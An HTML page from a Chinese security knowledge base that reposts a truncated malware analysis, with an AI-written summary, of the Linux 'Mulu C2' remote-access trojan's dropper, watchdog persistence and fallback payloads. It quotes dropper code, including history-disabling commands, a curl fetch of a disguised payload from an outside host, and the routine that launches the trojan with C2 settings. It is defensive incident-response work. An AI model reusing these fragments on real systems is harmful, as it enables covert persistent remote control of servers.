@@ -1,0 +1,333 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Linux Mulu C2 远控木马投递链与多形态载荷分析 - 安全知识库</title>
+    <style>
+        :root {
+            --primary: #2196f3;
+            --primary-dark: #1976d2;
+            --accent: #00bcd4;
+            --bg: #f5f7fa;
+            --card-bg: #ffffff;
+            --text: #333;
+            --text-light: #666;
+            --border: #e0e0e0;
+            --tag-bg: #e3f2fd;
+            --tag-text: #1565c0;
+            --danger: #f44336;
+        }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, "PingFang SC", "Microsoft YaHei", sans-serif;
+            background: var(--bg);
+            color: var(--text);
+            line-height: 1.6;
+        }
+        /* 顶部横幅 */
+        .hero {
+            background: linear-gradient(135deg, var(--primary), var(--accent));
+            color: #fff;
+            padding: 60px 20px 40px;
+            text-align: center;
+            box-shadow: 0 4px 20px rgba(0,0,0,.15);
+        }
+        .hero h1 { font-size: 2.4em; margin-bottom: 10px; }
+        .hero p { font-size: 1.1em; opacity: .9; }
+        .hero .stats { margin-top: 20px; display: flex; justify-content: center; gap: 30px; flex-wrap: wrap; }
+        .hero .stat { text-align: center; }
+        .hero .stat .num { font-size: 2em; font-weight: 700; }
+        .hero .stat .label { font-size: .85em; opacity: .85; }
+        /* 导航/筛选 */
+        .toolbar {
+            background: var(--card-bg);
+            padding: 15px 20px;
+            border-bottom: 1px solid var(--border);
+            position: sticky; top: 0; z-index: 100;
+            box-shadow: 0 2px 8px rgba(0,0,0,.06);
+        }
+        .toolbar-inner {
+            max-width: 1200px; margin: 0 auto;
+            display: flex; gap: 12px; align-items: center; flex-wrap: wrap;
+        }
+        .toolbar input[type="text"] {
+            flex: 1; min-width: 200px;
+            padding: 8px 14px; border: 1px solid var(--border);
+            border-radius: 20px; font-size: .95em; outline: none;
+        }
+        .toolbar input[type="text"]:focus { border-color: var(--primary); }
+        .toolbar select {
+            padding: 8px 12px; border: 1px solid var(--border);
+            border-radius: 20px; background: #fff; cursor: pointer; font-size: .9em;
+        }
+        /* 标签云 */
+        .tag-cloud {
+            max-width: 1200px; margin: 20px auto; padding: 0 20px;
+            display: flex; gap: 10px; flex-wrap: wrap; justify-content: center;
+        }
+        .tag-cloud a {
+            padding: 5px 14px; background: var(--tag-bg); color: var(--tag-text);
+            border-radius: 15px; text-decoration: none; font-size: .85em;
+            transition: .2s;
+        }
+        .tag-cloud a:hover { background: var(--primary); color: #fff; }
+        .tag-cloud a .count { opacity: .6; font-size: .85em; }
+        /* 文章列表 */
+        .container { max-width: 1200px; margin: 0 auto; padding: 20px; }
+        .article-grid {
+            display: grid; grid-template-columns: repeat(auto-fill, minmax(340px, 1fr));
+            gap: 20px;
+        }
+        .card {
+            background: var(--card-bg); border-radius: 12px; overflow: hidden;
+            box-shadow: 0 2px 12px rgba(0,0,0,.08); transition: .25s;
+            display: flex; flex-direction: column;
+        }
+        .card:hover { transform: translateY(-4px); box-shadow: 0 8px 24px rgba(0,0,0,.12); }
+        .card-banner { width: 100%; height: 170px; object-fit: cover; background: linear-gradient(135deg,#eceff1,#cfd8dc); }
+        .card-body { padding: 16px 18px; flex: 1; display: flex; flex-direction: column; }
+        .card-meta { font-size: .8em; color: var(--text-light); margin-bottom: 8px; }
+        .card-meta .site-badge {
+            display: inline-block; padding: 2px 8px; border-radius: 10px;
+            background: var(--tag-bg); color: var(--tag-text); margin-right: 8px; font-weight: 600;
+        }
+        .card-title { font-size: 1.05em; font-weight: 600; margin-bottom: 8px; line-height: 1.4; }
+        .card-title a { color: var(--text); text-decoration: none; }
+        .card-title a:hover { color: var(--primary); }
+        .card-summary { font-size: .88em; color: var(--text-light); flex: 1; }
+        .card-tags { margin-top: 10px; display: flex; gap: 6px; flex-wrap: wrap; }
+        .card-tag {
+            padding: 2px 10px; border-radius: 12px; font-size: .75em;
+            background: var(--tag-bg); color: var(--tag-text);
+        }
+        .card-tag.unmatched { background: #fff3e0; color: #e65100; }
+        .card-footer { margin-top: 12px; display: flex; justify-content: space-between; align-items: center; }
+        .card-footer a.read { color: var(--primary); text-decoration: none; font-size: .85em; font-weight: 600; }
+        .card-footer a.read:hover { text-decoration: underline; }
+        /* 单文章详情 */
+        .detail { max-width: 860px; margin: 0 auto; padding: 30px 20px 60px; }
+        .detail h1 { margin-bottom: 12px; line-height: 1.3; }
+        .detail .meta { color: var(--text-light); margin-bottom: 24px; font-size: .9em; }
+        .detail .analysis {
+            background: var(--card-bg); border-radius: 12px; padding: 24px 28px;
+            box-shadow: 0 2px 12px rgba(0,0,0,.06); white-space: pre-wrap;
+            line-height: 1.8; font-size: .95em;
+        }
+        .detail .section-title { margin: 20px 0 10px; font-size: 1.1em; color: var(--primary-dark); }
+        .back-link { color: var(--primary); text-decoration: none; margin-bottom: 20px; display: inline-block; }
+        .back-link:hover { text-decoration: underline; }
+        .empty { text-align: center; padding: 60px 20px; color: var(--text-light); }
+        footer { text-align: center; padding: 30px; color: var(--text-light); font-size: .85em; }
+        @media (max-width: 600px) {
+            .hero h1 { font-size: 1.6em; }
+            .article-grid { grid-template-columns: 1fr; }
+        }
+    </style>
+</head>
+<body>
+    <div class="hero">
+        <h1>📡 安全知识库</h1>
+        <p>技术博客文章 AI 分析与可视化收集</p>
+    </div>
+<div class="detail">
+    <a class="back-link" href="../index.html">← 返回列表</a>
+    <h1>Linux Mulu C2 远控木马投递链与多形态载荷分析</h1>
+    <div class="meta">
+        <span class="site-badge" style="display:inline-block;padding:2px 8px;border-radius:10px;background:#e3f2fd;color:#1565c0;font-weight:600;">xz</span>
+        发布日期：2026-08-10
+ · 作者：高音召华 · <a href="https://xz.aliyun.com/news/92662" target="_blank" rel="noopener" style="color:#2196f3;">查看原文 ↗</a>    </div>
+
+    <div style="margin-bottom:16px;">
+        <strong>原始标签：</strong>
+        <span style="padding:2px 8px;background:#f5f5f5;border-radius:8px;font-size:.8em;margin:2px;">二进制安全</span>
+    </div>
+
+    <div style="margin-bottom:20px;">
+        <strong>AI 匹配标签：</strong>
+        <div class="tag-group" style="margin-top:8px;">
+            <span class="card-tag" style="display:inline-block;padding:4px 12px;border-radius:12px;font-size:.9em;background:#e3f2fd;color:#1565c0;">主机安全</span>：LotL攻击、防御规避、持久化        </div>
+    </div>
+
+    <h2 class="section-title">📋 AI 分析报告</h2>
+    <div class="analysis">攻击事件背景：
+文章记录了一次针对客户 Linux 服务器的远控木马（Mulu C2）攻击的应急分析与溯源过程。事件发生在「特殊时期」（敏感时间窗口），攻击行为被态势感知设备捕获——攻击者通过 curl 从 47.xx.xx.xx 下载伪装成 CSS 样式文件（chunk-12a394d6.css，实为 zip 压缩包）的木马投递器。安全团队从投递器脚本入手，逐层分析其投放的 s（shell 回退载荷）、p（python3 载荷）、p2（python2 载荷）与 mulu-agent-c（主 ELF 木马）四个恶意文件，完整还原了投递链与多形态载荷体系。
+
+时间线：
+文章发布于 2026-08-10，攻击发生在发布前近期。攻击链执行顺序为：态势设备捕获投递器下载行为 → 投递器落地执行（反取证清理 → 清除旧节点 ID/锁文件 → 探测可执行目录 → 多协议下载主 ELF → ELF 魔术数校验 → nohup 后台启动并注入 C2 配置 → 安装看门狗保活）→ 若主 ELF 三次启动失败则降级加载 shell/python 回退载荷维持回连。
+
+攻击原理：
+整条投递链遵循「投递器 → 主载荷 → 看门狗保活 → 多级降级兜底」的编排逻辑：
+1. 投递器自身不具备窃取/远控功能，唯一目标是将真正载荷投递并启动到目标主机；
+2. 投递器先设置 HISTFILE=/dev/null、unset 历史变量实现反取证，再通过 pick_dir 依次探测 XDG_RUNTIME_DIR → /dev/shm → /var/tmp → /tmp → $HOME → .，寻找可写且未挂 noexec 的目录；
+3. dl() 多协议下载器按优先级尝试 curl（3 种参数变体）、wget（2 种变体）、busybox wget、python3/python urllib、perl LWP::Simple 共 6 类方式下载载荷，每步校验文件非空；
+4. is_elf() 读取文件头 4 字节校验魔术数 7f454c46，防止 CDN 缓存错误或链路污染导致执行垃圾数据；
+5. start_bin() 以 nohup 后台启动主 ELF，通过环境变量（MULU_C2/MULU_C2_LIST/MULU_TK/MULU_ALLOW_ARGS）与命令行参数双通道注入 C2 配置，启动失败时复制二进制到 /var/tmp、/tmp、$HOME、/dev/shm 等目录逐一重试对抗 noexec，最终以 pgrep 兜底确认；
+6. install_wd() 生成内嵌 while 死循环的看门狗脚本，以 45~95 秒随机抖动周期检查主木马进程存活，被杀则自动重新拉起；
+7. 主控流程最多重试 3 次（下载 → 启动 → 装看门狗），彻底失败后依次降级执行 start_sh（shell 载荷）与 start_py（python3/python2 载荷），确保攻击者至少保留一个回连入口。
+
+攻击详情：
+- C2 通信契约：主 C2 为 http://47.xx.xx.xx（明文 HTTP），通信 Token 为 sbScLgnSQp...FAxBU3U，四个载荷端点位于 /.svc/68b0e19e/11080546/ 路径下（c/s/p/p2），UA 统一伪装为 Chrome 120；
+- shell 载荷（s 文件）：工作目录三级降级（内存盘 → /var/tmp → /tmp）；以 .font-unix-id/.font-unix-lock 实现单实例锁与受害机唯一 ID（伪装为 X11 字体服务文件）；主循环向 /agent_sh 发送心跳（携带主机名、用户、系统架构），向 /agent_sh_poll 轮询下发命令（CMD: 前缀格式，命令体 base64 编码），经 sh -c 执行任意命令后，将输出 base64 编码并以 POST 回传 /agent_sh_result（大输出用 --data-urlencode out@file 绕过 ARG_MAX），执行完毕删除临时文件；具备上线抖动（0~12 秒错峰回连）、C2 列表轮换、失败退避（上限 12 秒）机制；
+- python 载荷（p 文件）：节点 ID 存于 /dev/shm/.Xpy-cache（内存盘，重启即失，隐蔽性强）；通过 WebSocket 长连接与 /agent 端点通信，握手使用协议标准 GUID 258EAFA5-E914-47DA-95CA-C5AB0DC85B11，相比 shell 载荷的 HTTP 轮询属于通信能力升级；
+- 主 ELF（mulu-agent-c）：支持交互式 PTY 终端（需实时 WebSocket），是能力最强的核心客户端，被优先投放。
+
+攻击特征：
+1. 防御规避手段密集且体系化：投递器与 shell 载荷均清空/禁用 shell 命令历史实现反取证；持久化与身份文件伪装为系统文件名（.font-unix-id、.Xpy-cache、.sys-id 等模仿 X11 字体服务/缓存文件）；心跳、轮询、看门狗周期均叠加随机抖动（0~12 秒、1~3 秒、45~95 秒）规避固定周期流量检测；投递器清除旧节点 ID/锁文件形成「复活机制」，每次重跑生成新节点 ID 规避基于去重的封禁；多目录复制重试对抗 noexec 挂载；UA 伪装 Chrome 120；命令 base64 编码规避关键字检测；投递器伪装为 .css 资源文件。
+2. 持久化机制顽固：看门狗死循环周期性保活，主进程被 kill 后自动重启，形成「杀不死」机制，单纯 kill 主进程无效，必须先清除看门狗及其载体；节点 ID 文件复用使主机重启后 C2 仍能识别同一受害机，支持长期控制；多实例/复活机制使已删除的旧安装保持禁用状态而新命令获得新 ID。
+3. LotL（Living off the Land）特征显著：整条投递链大量滥用系统自带合法工具——curl/wget/busybox/python/perl 实现多协议下载与 C2 通信，base64 做编解码，sh -c 执行命令，nohup/pgrep/kill -0 管理进程存活，在精简系统与受限环境下无需投递额外依赖即可运行。
+4. 多形态载荷与降级兜底体系：ELF（交互式 PTY 终端）→ shell（HTTP 轮询）→ python3/python2（WebSocket 长连接）三级载荷覆盖不同架构、noexec、权限场景；下载失败时还可通过 curl|sh、wget -O-|sh 管道直接执行（无文件执行兜底）。
+5. 工程化健壮性强：ELF 魔术数校验、文件非空校验、双工具兜底（curl/wget、GNU/BSD base64 双写法）、大输出文件化传输、失败层层吞错保证脚本不中断，体现出成熟的恶意软件工程能力。</div>
+    <p style="margin-top:10px;color:#999;font-size:.8em;">分析时间：2026-12-19T20:09:56</p>
+
+    <h2 class="section-title">📄 文章正文</h2>
+    <div class="analysis" style="white-space:pre-wrap;">一、背景
+在最近特殊时期，客户服务器遭遇远控木马攻击，这里对遇到的C2木马展开分析。
+二、摘要
+本文记录了一次基于Linux的后门的分析过程。分析从投递器脚本入手，由投递器带出s、p、p2、mulu-agent-c 四个文件，文章分别对投递器和四个恶意文件进行详细分析。
+三、木马投递器样本下载&amp;分析
+什么是投递器?
+投递器（Dropper ) 它自身一般不具备窃取、远控、挖矿等最终恶意功能，唯一目标是
+把真正的恶意载荷（Payload）投递并启动到目标主机
+。
+1、投递器下载
+态势设备抓到到攻击者首先执行木马投递器下载操作，这里从投递器开始分析。
+curl
+http: //47.xx.xx.xx/assets/css/chunk-12a394d6.css
+-o 1111.zip（伪装成.css文件）
+解压缩
+打开样本文件
+2、威胁情报平台分析
+（1）VT标记为木马程序，文件类型为shell。
+（2）安恒云沙箱标记为
+MalSusp木马
+3、功能模块分析
+这部分直接用编辑器打开shell文件，下面按照获取的从前往后逐个函数及指令分析。
+模块 1：隐蔽与反取证（
+2-3行
+）
+# 【反取证】设置历史文件为 /dev/null、历史大小为 0，并限定PATH到常用系统目录
+export HISTFILE=/dev/null HISTSIZE=0 PATH=/usr/bin:/bin:/usr/sbin:/sbin:/usr/local/bin
+# 【反取证】再 unset 历史相关变量，确保 bash/zsh 都不记录命令历史
+unset HISTFILE HISTSIZE HISTFILESIZE
+这部分主要是清空并禁用 shell 命令历史记录，确保后续下载、执行等行为不被写入
+.bash_history
+等文件。
+模块 2：配置与网络端点（
+4-12
+）
+固定常量，构成与 C2 的通信契约：
+变量
+值
+用途
+UL
+http://47.xx.xx.xx
+C2 服务器（主，可扩展为列表）
+U
+UL
+的首字段
+当前 C2 地址
+K
+sbScLgnSQp...FAxBU3U
+通信 Token / 鉴权密钥
+CP
+/.svc/.../c
+主 ELF 木马下载端点
+SP
+/.svc/.../s
+shell 回退载荷端点
+PP
+/.svc/.../p
+python3 载荷端点
+P2P
+/.svc/.../p2
+python2 载荷端点
+A
+Chrome 120 UA
+伪装为正常浏览器
+模块 3：可执行目录探测
+pick_dir
+（
+13-26
+）
+依次测试目录: XDG_RUNTIME_DIR → /dev/shm → /var/tmp → /tmp → $HOME → .
+每个目录: 写入 exit-0 测试脚本 → chmod 700 → 执行成功?
+  └─ 成功: 返回该目录（既能写、又能执行）
+  └─ 失败: 继续下一个
+全失败: 回退 /tmp
+这部分主要功能是寻找一个可写且未挂载 noexec 的目录，确定的目录用于存放木马二进制。（典型的&#34;环境自适应&#34;绕过手段。）
+模块 4：旧实例清理与复活机制（
+28-30
+）
+代码里翻译下看看
+#manual relaunch: clear old node ids/locks so deleted old install stays banned but this fresh command gets a new id
+翻译：手动重新启动：清除旧的节点ID/锁，使已删除的旧安装保持被禁状态，而此新命令可获得一个新的ID
+删除各目录下的旧 id/lock/cache 文件:
+.font-unix-id 
+.font-unix-lock 
+.Xpy-cache 
+.Xpy2-cache
+.sys-id 
+.sys-id.lock 
+.user-id 
+.user-id.lock
+这部分清除上一轮安装遗留的节点标识与锁文件。这是多实例/复活机制——使得每次重跑都能生成新节点 ID（规避去重封禁），同时不影响已被运维清理的旧节点记录。
+模块 5：多协议下载器
+dl() （
+&lt;font style=&#34;background-color:#E7E9E8;&#34;&gt;34-58&lt;/font&gt;
+）
+按优先级尝试 6 种下载方式：
+工具
+备注
+curl
+3 种参数变体（含超时、UA）
+wget
+2 种参数变体
+busybox wget
+精简系统
+python3 + urllib
+现代 Python
+python + urllib
+旧 Python
+perl + LWP::Simple
+老式服务器
+这部分主要功能是通过不同方式下载病毒文件，每步都校验
+[ -s &#34;$out&#34; ]
+（文件非空）才算成功。
+模块 6：ELF 合法性校验
+is_elf()
+（
+67-80
+）
+读取文件头 4 字节, 判定是否等于魔术数 7f454c46 (即 &#34;\x7fELF&#34;)
+依次尝试: od → hexdump → dd
+若工具链缺失, 退化为&#34;文件 &gt;10KB 即视为有效&#34;
+这部分主要功能是校验下载的载荷是否为 Linux ELF 可执行文件，防止因 CDN 缓存错误、C2 故障、链路污染而执行垃圾数据。
+模块 7：主木马启动器
+start_bin（）
+（
+81-109
+）
+# 【函数 start_bin】启动主ELF木马，注入C2配置；失败则在多目录间重试
+start_bin(){
+  is_elf &#34;$BIN&#34; || return 1       # 先校验是ELF
+  chmod +x &#34;$BIN&#34; 2&gt;/dev/null || chmod 755 &#34;$BIN&#34; 2&gt;/dev/null  # 赋可执行权限
+  RUN=&#34;$BIN&#34;
+  # nohup 后台启动；通过环境变量注入C2地址/列表/Token，同时argv也传一份
+  MULU_ALLOW_ARGS=1 MULU_C2=&#34;$U&#34; MULU_C2_LIST=&#34;$UL&#34; MULU_TK=&#34;$K&#34; nohup &#34;$RUN&#34; &#34;$U&#34; &#34;$K&#34; &#34;$UL&#34; &lt;/dev/null &gt;/dev/null 2&gt;&amp;1 &amp;
+  BPID=$!
+  sleep 3; kill -0 &#34;$BPID&#34; 2&gt;/dev/null &amp;&amp; return 0   # 等3s，进程还在=成功
+  sleep 3; kill -0 &#34;$BPID&#34; 2&gt;/dev/null &amp;&amp; return 0   # 再等3s
+  sleep 2; kill -0 &#34;$BPID&#34; 2&gt;/dev/null &amp;&amp; return 0   # 再等2s
+  # 若失败（noexec或崩溃）：复制到其它可写目录逐一重试
+  for d in /var/tmp /tmp &#34;$HOME&#34; /dev/shm .; do
+    [ -n &#34;$d&#34; ] &amp;&amp; [ -w &#34;$d&#34; ] || continue
+    nb=&#34;$d/.x$R&#34;
+    [ &#34;$nb&#34; = &#34;$BIN&#34; ] &amp;&amp; continue
+    cp -f &#34;$BIN&#34; &#34;$nb&#34; 2&gt;/dev/null || conti
+...(正文已截断，完整内容请查看原文)</div>
+</div>
+    <footer>
+        由知识收集程序自动生成 · 数据来源：xz    </footer>
+</body>
+</html>
